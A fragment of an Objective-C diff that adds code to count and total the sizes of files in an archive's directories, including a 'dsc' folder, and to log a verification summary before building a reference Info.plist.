+                        hexFilesTotal++;
+                        unsigned long long sz = [(NSNumber *)[[fm attributesOfItemAtPath:[dd stringByAppendingPathComponent:fn] error:nil] objectForKey:NSFileSize] unsignedLongLongValue];
+                        hexBytesTotal += sz;
+                    }
+                }
+                NSString *dscDir = [archiveRoot stringByAppendingPathComponent:@"dsc"];
+                NSArray *dscFiles = [fm contentsOfDirectoryAtPath:dscDir error:nil];
+                NSMutableString *dscInfo = [NSMutableString string];
+                unsigned long long dscBytes = 0;
+                NSUInteger dscReal = 0;
+                for (NSString *fn in dscFiles ?: @[]) {
+                    if ([fn hasPrefix:@"."]) continue;
+                    dscReal++;
+                    unsigned long long sz = [(NSNumber *)[[fm attributesOfItemAtPath:[dscDir stringByAppendingPathComponent:fn] error:nil] objectForKey:NSFileSize] unsignedLongLongValue];
+                    dscBytes += sz;
+                    if (dscInfo.length < 400) [dscInfo appendFormat:@"%@=%llu ", fn, sz];
+                }
+                KPXT4Out(report, @"uuArchive local verify: hexDirsNonEmpty=%lu hexFiles=%lu hexBytes=%llu dscFiles=%lu dscBytes=%llu {%@}",
+                         (unsigned long)hexDirsNonEmpty, (unsigned long)hexFilesTotal, hexBytesTotal, (unsigned long)dscReal, dscBytes, dscInfo);
+            }
 
             // Build proper reference Info.plist (OSArchiveVersion=5 schema)
             char buuid[64] = {0};
